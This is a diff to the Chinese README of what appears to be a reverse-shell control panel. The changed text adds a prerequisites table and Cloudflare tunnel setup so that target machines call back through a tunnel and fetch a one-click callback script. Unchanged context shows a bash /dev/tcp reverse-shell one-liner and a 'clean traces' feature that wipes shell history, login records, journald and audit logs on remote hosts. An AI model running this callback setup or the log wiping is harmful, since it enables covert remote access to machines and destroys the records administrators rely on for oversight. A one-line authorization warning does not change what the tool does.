@@ -301,11 +301,25 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
 
 **一键清理痕迹**：SSH 终端右上角、Netcat / 回连窗口标题栏的「清理」按钮，会把「脚本中心」里的 `清理登录痕迹`（`clean-traces`）脚本以 base64 分块写入远端临时文件后执行，执行完即删除。脚本内容统一在「脚本中心」编辑，改一次对所有终端生效；覆盖 shell / 工具历史、`wtmp`/`btmp`/`lastlog`、常见发行版系统日志、journald 与 audit，非 root 时只清当前用户痕迹。
 
-**前置条件**
+**必要条件（缺一不可，先对照这张表准备）**
 
-- Cloudflare：一条命名隧道 + 该域名的 TCP ingress 指向本服务 4433（另配一个 HTTP 域名 `r18.51pwn.com` 用于下发脚本），见下文「cloudflared 本地配置」；
-- GitHub（仅面板一键方式需要）：`gh` 已登录，令牌含 `repo`、`workflow`、`delete_repo`；
-- 本服务：监听端口与 ingress 一致；Docker 部署时把 `/var/run/docker.sock` 挂进容器，并把「执行位置」设为 `docker exec 外部容器`，借用宿主机容器里的 gh / cloudflared。
+| 条件 | 用途 | 默认值 / 做法 |
+| --- | --- | --- |
+| Cloudflare 账号 + 一条命名隧道 | 把公网流量送回本服务；需要 tunnel token 或 credentials JSON（本程序不保存这些内容） | `cloudflared tunnel create <名字>` |
+| TCP 回连域名 | 专供 shell 回连的子域名 | `rsh.51pwn.com`，ingress 指向 `tcp://host.docker.internal:4433` |
+| 脚本下发域名（HTTP） | 给远端机器下发一键回连脚本，任何路径都返回脚本 | `r18.51pwn.com`，ingress 指向 `http://host.docker.internal:8088` |
+| 两条 DNS 记录 | 两个域名都要指向隧道（Cloudflare 上即 proxied 的 CNAME 到 `<tunnel-id>.cfargotunnel.com`） | `cloudflared tunnel route dns <隧道名> <域名>` |
+| Docker（容器部署时） | 发布 `4433`（shell）与 `8088`（Web 与脚本）；挂载 `/var/run/docker.sock`；加 `extra_hosts: host.docker.internal:host-gateway` | 见 `docker-compose.yml` |
+| GitHub CLI（仅面板一键方式） | 建仓、写工作流、推 tag、删仓 | `gh auth login`，令牌含 `repo`、`workflow`、`delete_repo` |
+| 目标机器 | 执行回连脚本 | 需要 `curl` + `sh`，以及 `python3`（含 pty）或 `socat`；cloudflared 缺失时脚本自动下载 |
+
+**不需要**：公网 IP、路由器端口映射、入站防火墙放行。
+
+补充说明：
+
+- Docker 部署时 gh / cloudflared 通常不在本镜像里：把 `/var/run/docker.sock` 挂进来，并把「执行位置」设为 `docker exec 外部容器`，填宿主机上已装 gh + cloudflared 且已 `gh auth login` 的容器名；此时 cloudflared 回源必须写 `host.docker.internal`，不能写 `127.0.0.1`。
+- 监听端口（默认 4433）必须与 rsh 域名的 ingress 一致；改了端口要同步改 ingress 并重启 cloudflared。
+- 域名启用 Cloudflare Access 时，回连脚本要带 `CF_ACCESS_CLIENT_ID` / `CF_ACCESS_CLIENT_SECRET`，工作流则从仓库 Secrets 读取。
 
 > ⚠️ 该能力等价于把一台机器的 shell 交给浏览器。请只在你拥有明确授权的机器上使用，并给隧道域名配置 Cloudflare Access 服务令牌或限制来源。
 
@@ -325,8 +339,22 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
    ```
 
    cloudflared 跑在 Docker 里时，回源地址改成 `tcp://host.docker.internal:4433`，并保证宿主机 4433 可达。
-3. 自测：`cloudflared access tcp --hostname rsh.51pwn.com --url 127.0.0.1:4433`，另开终端 `nc 127.0.0.1 4433`。
-4. 临时测试也可以直接 `cloudflared tunnel --url tcp://127.0.0.1:4433`，把输出域名填回面板；快速隧道域名随机、不保证稳定。
+3. **脚本下发域名（HTTP ingress，必须另配一条）**：`r18.51pwn.com` 用来给远端机器下发一键回连脚本，本服务对该 Host 的任何路径都返回脚本；DNS 同样指向隧道：
+
+   ```bash
+   cloudflared tunnel route dns <隧道名> r18.51pwn.com
+   ```
+
+   ```yaml
+   - hostname: r18.51pwn.com
+     service: http://host.docker.internal:8088
+     originRequest:
+       httpHostHeader: r18.51pwn.com
+   ```
+
+   两条域名的 DNS 都应是指向 `<tunnel-id>.cfargotunnel.com` 的 proxied CNAME；改完 `config.yml` 需要重启 cloudflared 才生效。
+4. 自测：`cloudflared access tcp --hostname rsh.51pwn.com --url 127.0.0.1:4433`，另开终端 `nc 127.0.0.1 4433`；脚本域名用 `curl -fsSL https://r18.51pwn.com | head -3` 验证。
+5. 临时测试也可以直接 `cloudflared tunnel --url tcp://127.0.0.1:4433`，把输出域名填回面板；快速隧道域名随机、不保证稳定。
 
 **GitHub 环境准备**：安装 gh（<https://github.com/cli/cli/releases>，macOS 可 `brew install gh`）→ `gh auth login` → 确认令牌有 `repo`、`workflow`、`delete_repo` 权限（缺 `workflow` 时 GitHub 对工作流写入会返回 404，用 `gh auth refresh -s workflow` 补；容器部署时要再把新令牌同步进「执行位置」指向的那个容器：`gh auth token | docker exec -i <容器> gh auth login --with-token`）→ 仓库 Settings → Actions 允许运行工作流 → 启用 Cloudflare Access 时在仓库 Secrets 配 `CF_ACCESS_CLIENT_ID` / `CF_ACCESS_CLIENT_SECRET`。
 
